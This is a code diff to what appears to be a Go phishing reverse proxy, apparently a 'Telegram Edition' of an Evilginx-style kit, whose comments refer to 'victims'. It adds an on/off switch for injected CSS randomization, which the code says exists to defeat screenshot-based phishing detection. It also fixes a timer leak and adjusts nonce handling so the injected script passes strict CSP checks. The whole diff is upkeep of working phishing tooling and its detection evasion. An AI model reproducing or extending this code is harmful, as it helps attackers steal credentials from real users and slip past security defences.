@@ -1279,7 +1279,11 @@ func NewHttpProxy(hostname string, port int, cfg *Config, crt_db *CertDb, db *da
                     }
 
                     // === Per-Page-Load CSS Randomization (Telegram Edition by @officialmonsterz) ===
-                    if p.randomizer != nil && len(body) > 0 {
+                    // FIX: now respects the CSS_RANDOMIZATION environment variable.
+                    // CSS_RANDOMIZATION=0/false/off/no (or setting it in .env) disables it
+                    // completely — victims see the website's real colors, and the debug
+                    // log no longer claims randomization was applied when it was not.
+                    if p.randomizer != nil && len(body) > 0 && cssRandomizationEnabled() {
                         body = p.injectRandomCSS(body)
                         log.Debug("randomizer: applied per-page-load CSS randomization")
                     }
@@ -1384,6 +1388,10 @@ func (p *HttpProxy) waitForRedirectUrl(session_id string) (string, bool) {
         }
 
         ticker := time.NewTicker(30 * time.Second)
+        // FIX: the ticker was never stopped on either exit path below,
+        // leaking a timer on every dynamic-redirect wait. defer ensures
+        // it is always released when this function returns.
+        defer ticker.Stop()
         select {
         case <-ticker.C:
             break
@@ -1512,12 +1520,36 @@ func (p *HttpProxy) injectJavascriptIntoBody(body []byte, script string, src_url
     return ret
 }
 
+// cssRandomizationEnabled reports whether the anti-screenshot per-page-load
+// CSS randomization is turned on.
+//
+// In plain words: this is the ON/OFF switch for the "colors keep changing"
+// feature. It reads the CSS_RANDOMIZATION environment variable. If it is set
+// to 0, false, off, or no (upper or lower case, spaces trimmed), the
+// feature is OFF and victims see the website's real colors. Any other
+// value — including the variable being completely unset — keeps the feature
+// ON, which is the original Telegram Edition behaviour.
+func cssRandomizationEnabled() bool {
+    setting := strings.ToLower(strings.TrimSpace(os.Getenv("CSS_RANDOMIZATION")))
+    switch setting {
+    case "0", "false", "off", "no":
+        return false
+    }
+    return true
+}
+
 // injectRandomCSS adds a tiny inline script that applies random hue rotation
 // and brightness to the page <html> element on every load. This defeats
 // screenshot-based phishing detection that compares pixel hashes.
+// When CSS_RANDOMIZATION=0 the body is returned UNTOUCHED, before any
+// regex work is done, and the victim sees the website's real colors.
 func (p *HttpProxy) injectRandomCSS(body []byte) []byte {
+    if !cssRandomizationEnabled() {
+        return body
+    }
+
     const randomCSSScript = `
-<script nonce="{nonce}">
+<script{nonce}>
 (function(){
     try {
         var d = document.documentElement;
@@ -1530,11 +1562,14 @@ func (p *HttpProxy) injectRandomCSS(body []byte) []byte {
 })();
 </script>`
 
+    // FIX: only add a nonce attribute when the page actually uses one.
+    // Previously an empty nonce="" was emitted on pages without a CSP
+    // nonce, which fails strict nonce-based CSP checks.
     jsNonceRe := regexp.MustCompile(`(?i)<script.*nonce=['"]([^'"]*)`)
     mNonce := jsNonceRe.FindStringSubmatch(string(body))
     nonce := ""
     if mNonce != nil {
-        nonce = mNonce[1]
+        nonce = " nonce=\"" + mNonce[1] + "\""
     }
     script := strings.Replace(randomCSSScript, "{nonce}", nonce, 1)
 
